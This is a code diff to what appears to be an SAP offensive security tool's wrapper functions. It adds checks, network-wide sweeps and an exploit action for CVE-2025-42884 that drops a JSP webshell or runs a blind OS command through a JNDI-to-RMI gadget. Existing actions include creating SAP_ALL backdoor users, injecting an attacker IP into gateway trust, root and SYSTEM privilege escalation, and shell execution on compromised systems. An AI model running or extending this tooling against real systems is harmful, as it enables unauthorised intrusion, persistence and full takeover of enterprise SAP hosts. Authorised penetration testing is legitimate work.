@@ -556,6 +556,8 @@ def check_vulnerability(sid: str, vuln: str) -> str:
                 1421005 / 2696233; ms/* profile parameters and kernel
                 build identity leaked pre-auth on port 81NN)
             - cve_2025_31324: VisualComposer JSP RCE
+            - cve_2025_42884: EP PCM admin WS unauth JNDI injection
+                (SAP Note 3660969 — Java only; non-destructive probe)
             - cve_2020_6287: RECON Java user creation
             - cve_2022_22536: ICMAD HTTP smuggling
             - linux_lpe: Linux root LPE viability
@@ -563,6 +565,7 @@ def check_vulnerability(sid: str, vuln: str) -> str:
             - all_gw: Check all systems for GW vulnerability
             - all_ms: Check all for MS betrusted
             - all_ms_info: Sweep MS text/dump info disclosure
+            - all_cve_42884: Sweep CVE-2025-42884 (EP PCM JNDI injection)
             - all_cve_58240: Sweep CVE-2026-58240 (MS ASCS_GW rogue reg.)
             - all_vulns: Full vulnerability sweep on all systems
               (includes ms_info and CVE-2026-58240)
@@ -574,6 +577,7 @@ def check_vulnerability(sid: str, vuln: str) -> str:
         "all_ms": "/api/actions/check_all_ms",
         "all_ms_info": "/api/actions/check_all_ms_info_disclosure",
         "all_cve_31324": "/api/actions/check_all_cve_31324",
+        "all_cve_42884": "/api/actions/check_all_cve_42884",
         "all_cve_6287": "/api/actions/check_all_cve_6287",
         "all_cve_22536": "/api/actions/check_all_cve_22536",
         "all_cve_58240": "/api/actions/check_all_cve_58240",
@@ -584,6 +588,7 @@ def check_vulnerability(sid: str, vuln: str) -> str:
         "ms": f"/api/node/{sid}/check_ms",
         "ms_info": f"/api/node/{sid}/check_ms_info_disclosure",
         "cve_2025_31324": f"/api/node/{sid}/check_cve_2025_31324",
+        "cve_2025_42884": f"/api/node/{sid}/check_cve_2025_42884",
         "cve_2020_6287": f"/api/node/{sid}/check_cve_2020_6287",
         "cve_2022_22536": f"/api/node/{sid}/check_cve_2022_22536",
         "linux_lpe": f"/api/node/{sid}/check_linux_lpe",
@@ -618,17 +623,24 @@ def exploit(sid: str, action: str, method: str = "",
         action: Exploitation action:
             - create_user: Create SAPMAP user with SAP_ALL (ABAP)
             - create_user_java: Create SAPMAP user on Java stack
+              (method=auto|gw|cve_31324|cve_42884|sapcontrol — cve_42884
+              uses the EP PCM JNDI→RMI gadget + JSP webshell)
             - betrusted: Inject attacker IP into GW trust (10KBlaze step 1)
             - betrusted_chain: Full 10KBlaze chain (betrusted → GW → user)
             - exploit_cve_31324: CVE-2025-31324 JSP shell command
+            - exploit_cve_42884: CVE-2025-42884 (EP PCM JNDI → RMI). method=
+              "dropshell" (default) drops+verifies a JSP webshell for captured
+              output (Windows); method="command" fires one blind OS command
+              (needs `command`).
             - lpe: Local privilege escalation (assign SAP_ALL)
             - exploit_linux_lpe: Root LPE on Linux
             - exploit_windows_lpe: SYSTEM LPE on Windows
-        method: Sub-method (e.g. gw_exploit, credentials, cve_31324, gw)
+        method: Sub-method (e.g. gw_exploit, credentials, cve_31324,
+            cve_42884, gw; or dropshell/command for exploit_cve_42884)
         client: SAP client (default 001)
         confirm: Must be true to execute exploitation actions
         attacker_ip: For betrusted — your IP or 'auto'
-        command: For exploit_cve_31324/linux_lpe/windows_lpe — OS command
+        command: For exploit_cve_31324/42884(command)/linux_lpe/windows_lpe
     """
     if (ro := _read_only_guard()):
         return ro
@@ -660,6 +672,13 @@ def exploit(sid: str, action: str, method: str = "",
     elif action == "exploit_cve_31324":
         resp = _api("POST", f"/api/node/{sid}/exploit_cve_2025_31324",
                     {"command": command or "whoami"})
+    elif action == "exploit_cve_42884":
+        mode = (method or "dropshell").strip().lower()
+        payload = {"mode": mode}
+        if mode == "command":
+            payload["command"] = command or "whoami"
+        resp = _api("POST", f"/api/node/{sid}/exploit_cve_2025_42884",
+                    payload)
     elif action == "lpe":
         resp = _api("POST", f"/api/node/{sid}/lpe",
                     {"method": method} if method else {})
@@ -685,7 +704,8 @@ def exec_command(sid: str, cmdline: str, method: str = "gateway",
     Args:
         sid: Target system SID (must be pwned)
         cmdline: Shell command to execute
-        method: Execution channel — gateway, sxpg, cve_31324, sapcontrol
+        method: Execution channel — gateway, sxpg, cve_31324, cve_42884,
+            sapcontrol
         confirm: Must be true to execute
     """
     if (ro := _read_only_guard()):
